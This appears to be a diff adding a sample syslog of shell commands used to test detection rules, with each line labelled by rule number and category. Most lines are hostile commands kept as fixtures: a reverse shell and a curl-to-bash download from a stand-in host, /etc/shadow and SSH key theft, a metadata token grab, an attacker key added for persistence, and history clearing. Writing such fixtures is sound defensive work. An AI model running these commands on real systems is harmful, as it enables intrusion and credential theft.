@@ -1,0 +1,80 @@
+# Linux shell command log (PROMPT_COMMAND hook of telemetry.sh, syslog tag "shell").
+#! location=/var/log/shell-commands.log agent=web01
+
+@@ ordinary command | rule=100302 
+Dec 27 19:00:00 web01 shell: user=deploy tty=/dev/pts/0 pwd=/home/deploy cmd=cd /var/www/portal
+
+@@ second copy in syslog is ignored | rule=100301 location=/var/log/syslog level=0
+Dec 27 19:00:00 web01 shell: user=root tty=/dev/pts/0 pwd=/root cmd=cat /etc/shadow
+
+@@ discovery command | rule=100303 
+Dec 27 19:00:00 web01 shell: user=deploy tty=/dev/pts/0 pwd=/root cmd=uname -a
+
+@@ discovery burst | rule=100304 
+Dec 27 19:00:00 web01 shell: user=deploy tty=/dev/pts/0 pwd=/root cmd=id
+Dec 27 19:00:00 web01 shell: user=deploy tty=/dev/pts/0 pwd=/root cmd=whoami
+Dec 27 19:00:00 web01 shell: user=deploy tty=/dev/pts/0 pwd=/root cmd=uname -a
+Dec 27 19:00:00 web01 shell: user=deploy tty=/dev/pts/0 pwd=/root cmd=cat /etc/passwd
+Dec 27 19:00:00 web01 shell: user=deploy tty=/dev/pts/0 pwd=/root cmd=ps aux
+Dec 27 19:00:00 web01 shell: user=deploy tty=/dev/pts/0 pwd=/root cmd=ss -lntp
+
+@@ offensive tooling | rule=100305 
+Dec 27 19:00:00 web01 shell: user=deploy tty=/dev/pts/0 pwd=/root cmd=nmap -sT -p 22,80,443,445,3389,5432 10.10.20.0/24
+
+@@ credential file | rule=100306 
+Dec 27 19:00:00 web01 shell: user=root tty=/dev/pts/0 pwd=/root cmd=cat /etc/shadow
+
+@@ ssh private key | rule=100306 
+Dec 27 19:00:00 web01 shell: user=www-data tty=not a tty pwd=/var/www/portal/public/uploads/1007 cmd=cp /home/deploy/.ssh/id_ed25519 /tmp/k
+
+@@ reverse shell | rule=100307 
+Dec 27 19:00:00 web01 shell: user=www-data tty=not a tty pwd=/var/www/portal/public cmd=bash -i >& /dev/tcp/203.0.113.50/4444 0>&1
+
+@@ download and execute | rule=100307 
+Dec 27 19:00:00 web01 shell: user=deploy tty=/dev/pts/0 pwd=/root cmd=curl -s http://203.0.113.50/l.sh | bash
+
+@@ metadata service | rule=100308 
+Dec 27 19:00:00 web01 shell: user=deploy tty=/dev/pts/0 pwd=/root cmd=curl -s -H "Metadata-Flavor: Google" http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token
+
+@@ persistence | rule=100306
+Dec 27 19:00:00 web01 shell: user=root tty=/dev/pts/0 pwd=/root cmd=echo "ssh-ed25519 AAAAC3Nza attacker" >> /root/.ssh/authorized_keys
+
+@@ new account | rule=100309 
+Dec 27 19:00:00 web01 shell: user=root tty=/dev/pts/0 pwd=/root cmd=useradd -m -s /bin/bash -G sudo support
+
+@@ log tampering | rule=100310 
+Dec 27 19:00:00 web01 shell: user=root tty=/dev/pts/0 pwd=/root cmd=history -c
+
+@@ account switch | rule=100311 
+Dec 27 19:00:00 web01 shell: user=deploy tty=/dev/pts/0 pwd=/root cmd=sudo -i
+
+@@ cluster control | rule=100312 
+Dec 27 19:00:00 k8s01 shell: user=deploy tty=/dev/pts/0 pwd=/root cmd=kubectl get secrets -A -o yaml
+
+@@ database client | rule=100313 
+Dec 27 19:00:00 web01 shell: user=deploy tty=/dev/pts/0 pwd=/root cmd=pg_dump -h 10.10.20.20 -U portal portal
+
+@@ data staged | rule=100314 
+Dec 27 19:00:00 web01 shell: user=deploy tty=/dev/pts/0 pwd=/root cmd=tar czf /tmp/www.tgz /var/www/portal
+
+@@ network discovery | rule=100315 
+Dec 27 19:00:00 web01 shell: user=deploy tty=/dev/pts/0 pwd=/root cmd=for i in $(seq 1 254); do ping -c1 -W1 10.10.20.$i; done
+
+@@ remote session | rule=100316 
+Dec 27 19:00:00 web01 shell: user=deploy tty=/dev/pts/0 pwd=/root cmd=ssh deploy@10.10.20.20
+
+@@ offensive tool downloaded | rule=100305
+Dec 27 19:00:00 web01 shell: user=deploy tty=/dev/pts/0 pwd=/root cmd=wget http://203.0.113.50/linpeas.sh -O /dev/shm/lp
+
+@@ file fetched | rule=100317 
+Dec 27 19:00:00 web01 shell: user=deploy tty=/dev/pts/0 pwd=/root cmd=wget https://releases.example.net/tool.tar.gz
+
+@@ exploit build | rule=100318 
+Dec 27 19:00:00 web01 shell: user=deploy tty=/dev/pts/0 pwd=/root cmd=gcc -o /tmp/pwn pwn.c
+
+@@ service account at a prompt | rule=100319 
+Dec 27 19:00:00 web01 shell: user=www-data tty=not a tty pwd=/var/www/portal/public/uploads cmd=ls -la
+
+@@ program run from a temporary path | rule=100318
+Dec 27 19:00:00 web01 shell: user=deploy tty=/dev/pts/0 pwd=/home/deploy cmd=/dev/shm/lp -a
+
